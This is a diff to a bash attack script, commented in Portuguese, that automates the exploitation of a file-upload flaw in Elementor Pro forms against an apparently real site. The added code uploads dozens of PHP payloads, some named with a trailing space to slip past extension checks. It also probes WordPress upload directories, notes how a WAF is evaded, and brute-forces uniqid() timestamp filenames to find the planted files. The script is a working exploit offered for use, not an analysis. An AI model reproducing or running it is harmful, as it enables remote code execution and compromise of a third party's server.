@@ -147,16 +147,27 @@ warmup(){
 IDX="${1:-0}"
 SPEC="${2:-}"
 
-# --- R6 HOTSPOT mode (arg2 = "<epoch>-<php|phpsp>"): sem POST/ladder/ticket.
-# Varre UM epoch (deck 1M, TBUDGET 900s, wall 2 rodadas) no nome mais provavel
+# --- R6 HOTSPOT mode (arg2 = "<epoch>[-b2|-cN]-<php|phpsp>"): sem POST/ladder.
+# Varre UM epoch (deck 1M, TBUDGET 1500s, wall 2 rodadas) no nome mais provavel
 # dos arquivos: T1+-1 dos tickets R5 (uniqid() roda no segundo do
 # process_field, NAO no span do POST) ou t0 dos uploads antigos.
 # phpsp = probe de nome com ESPACO final (%20): recipe "phone.php " ->
 # pathinfo EXT = "php " -> o arquivo em disco carrega o espaco (upload.php
 # L423-424: ext = pathinfo(name); filename = uniqid().'.'.ext).
-if [[ -n "$SPEC" ]]; then
+# R7: DECKV por SUBSTRING (sufixos -b2/-cN no meio do spec nao quebram mais).
+#
+# --- R7 ORACLE mode (arg2 = "OTICKET"): ticket MIXTO (vazio + 30x oracleA.php
+# LISO + 30x "oracleB.php " com ESPACO) em epoch CONHECIDO -> settle de nome
+# + slash + dir de uma vez. Varre [T1+1, T1, T1-1] deck php (bonus; skew
+# medido origin = runner+1s -> T1+1 primeiro). Dirprobe antes do POST
+# (suspeita multisite: basedir pode ser uploads/sites/N; o index.php de 0B do
+# probe nao e o seed de 28B do Elementor = "// Silence is golden.").
+if [[ "$SPEC" == "OTICKET" ]]; then
+  LADDER=0; WINSET="TICKET2"; TBUDGET=1800; WALLMAX=2; DECKV=php
+  log "=== ORACLE TICKET START (idx=$IDX) ==="
+elif [[ -n "$SPEC" ]]; then
   LADDER=0; WINSET="SPEC"; TBUDGET=1500; WALLMAX=2
-  DECKV="${SPEC##*-}"
+  DECKV=php; [[ "$SPEC" == *phpsp* ]] && DECKV=phpsp
   SPEC_E="${SPEC%%-*}"
   log "=== HOTSPOT START spec=$SPEC (epoch $SPEC_E, deck $DECKV) ==="
 else
@@ -295,6 +306,33 @@ post_upload(){
     "${args[@]}" 2>/dev/null
 }
 
+# ORACLE: vazio + 30x oracleA.php (liso -> arquivo "X.php") + 30x
+# "oracleB.php " (espaco -> arquivo "X.php "); ambos x-php. Mesma receita do
+# ticket R5 (61 partes passou o WAF; 400 morreu em challenge HTML).
+post_mixed(){
+  local args=() i
+  args+=(-F "form_fields[field_57eeea8][]=@$OUT/empty.bin;filename=;type=")
+  for i in $(seq 1 30); do
+    args+=(-F "form_fields[field_57eeea8][]=@$OUT/payload.php;filename=oracleA.php;type=application/x-php")
+  done
+  for i in $(seq 1 30); do
+    args+=(-F "form_fields[field_57eeea8][]=@$OUT/payload.php;filename=oracleB.php ;type=application/x-php")
+  done
+  curl -s --retry 2 --retry-delay 2 -c "$OUT/wj.txt" -b "$OUT/wj.txt" --max-time 240 -A "$UA" -X POST "$AJAX/" \
+    -F action=elementor_pro_forms_send_form \
+    -F post_id=47 -F form_id=29ea748 -F queried_id=47 \
+    -F "referer_title=Contato - Rota Verde Goias" \
+    -F "form_fields[name]=Oracle CVE-2026-32475 idx=$IDX misto" \
+    -F "form_fields[email]=canario@example.com.br" \
+    -F "form_fields[message]=Oracle R7: 30A liso + 30B espaco; epochs conhecidos." \
+    -F "form_fields[assunto_ouvidoria]=Elogio" \
+    -F "form_fields[tipo_pessoa]=Pessoa fisica" \
+    -F "form_fields[field_1c798fe]=12.345.678/0001-90" \
+    -F "form_fields[field_9860879]=12.345.678/0001-90" \
+    -F "form_fields[field_15bd7d3]=$PHONEV" \
+    "${args[@]}" 2>/dev/null
+}
+
 LAD_FN=""; LAD_TY=""; LAD_EMP=0; LAD_I=0
 run_ladder(){
   local combo fn ty emp resp i=0
@@ -321,7 +359,39 @@ run_ladder(){
   return 1
 }
 
-if [[ -z "$SPEC" ]]; then
+if [[ "$SPEC" == "OTICKET" ]]; then
+
+# dirprobe ANTES do POST (suspeita multisite / dir errado na campanha toda):
+for d in "uploads/elementor/forms/" "uploads/sites/2/elementor/forms/" "uploads/sites/1/elementor/forms/" "uploads/sites/3/elementor/forms/"; do
+  pc=$(curl -s -o /dev/null -w '%{http_code}' --head --max-time 20 -A "$UA" "$BASE/wp-content/$d/index.php/")
+  log "dirprobe wp-content/$d -> $pc"
+done
+
+log "ticket: ORACLE misto = vazio + 30x oracleA.php (liso) + 30x 'oracleB.php ' (espaco) x x-php"
+T0=$(printf '%08x' "$(date +%s)")
+resp=$(post_mixed)
+printf '%s' "$resp" > "$OUT/resp.json"
+log "resposta ticket ($(wc -c < "$OUT/resp.json") B): $(head -c 400 "$OUT/resp.json" | tr '\n' ' ')"
+if head -c 20 "$OUT/resp.json" | grep -q '<'; then
+  log "resposta HTML (muro/challenge) - warmup + retry POST"
+  warmup || true
+  resp=$(post_mixed)
+  printf '%s' "$resp" > "$OUT/resp.json"
+  log "resposta-retry ($(wc -c < "$OUT/resp.json") B): $(head -c 400 "$OUT/resp.json" | tr '\n' ' ')"
+fi
+T1=$(printf '%08x' "$(date +%s)")
+log "epoch ticket: T0=$T0 T1=$T1 (span $(( 0x$T1 - 0x$T0 ))s)"
+if grep -q '"success":true' "$OUT/resp.json" 2>/dev/null; then
+  log "VALIDACAO OK (success:true) - 60 oracle landed (30A liso + 30B espaco)"
+  beacon "oracle-ok idx=$IDX T0=$T0 T1=$T1"
+elif grep -q '"success":false' "$OUT/resp.json" 2>/dev/null; then
+  log "VALIDACAO FALHOU - oracle DUD (0 arquivos) - idx=$IDX"
+  beacon "oracle-dud idx=$IDX T0=$T0 T1=$T1"
+else
+  log "VALIDACAO DESCONHECIDA (nao-JSON) - idx=$IDX"
+fi
+
+elif [[ -z "$SPEC" ]]; then
 
 if (( LADDER )); then
   if run_ladder; then
@@ -397,6 +467,7 @@ for w in $WINSET; do
     TAILS) for t in $(win_epochs 6b1b28a9); do EPOCHS+="$t"$'\n'; done
            for t in $(win_epochs 6b1b2ca8); do EPOCHS+="$t"$'\n'; done ;;
     SPEC) EPOCHS=$(printf '%08x\n' "$(( 0x$SPEC_E ))")$'\n' ;;
+    TICKET2) for t in $(( 0x$T1 + 1 )) $(( 0x$T1 )) $(( 0x$T1 - 1 )); do EPOCHS+="$(printf '%08x\n' "$t")"$'\n'; done ;;
   esac
 done
 EPOCHS=$(printf '%s' "$EPOCHS" | awk 'NF && !seen[$0]++')
